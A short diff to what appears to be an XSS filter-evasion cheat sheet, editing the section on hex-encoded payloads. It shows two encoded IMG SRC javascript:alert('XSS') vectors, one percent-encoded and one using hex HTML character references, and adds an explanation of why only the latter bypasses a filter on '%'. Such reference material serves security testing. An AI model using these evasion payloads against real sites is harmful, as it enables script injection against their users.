@@ -87,7 +87,9 @@ Hex, short for Hexadecimal, is a base 16 numbering system, meaning it has 16 dif
 <IMG SRC=%6A%61%76%61%73%63%72%69%70%74%3A%61%6C%65%72%74%28%27%58%53%53%27%29>
 ```
 
-A variation of the above string is given below. Use it when `%` is being filtered:
+This form only works if the application percent-decodes the value before writing it to the page. Browsers don't decode percent encoding when they look for the URL scheme, so they treat the encoded string as a relative URL instead of a `javascript:` URL.
+
+A variation that uses HTML character references is given below. The HTML parser decodes these before the URL is read, so it doesn't depend on the application decoding the value. Use it also when `%` is being filtered:
 
 ``` html
 <IMG SRC=&#x6A&#x61&#x76&#x61&#x73&#x63&#x72&#x69&#x70&#x74&#x3A&#x61&#x6C&#x65&#x72&#x74&#x28&#x27&#x58&#x53&#x53&#x27&#x29>
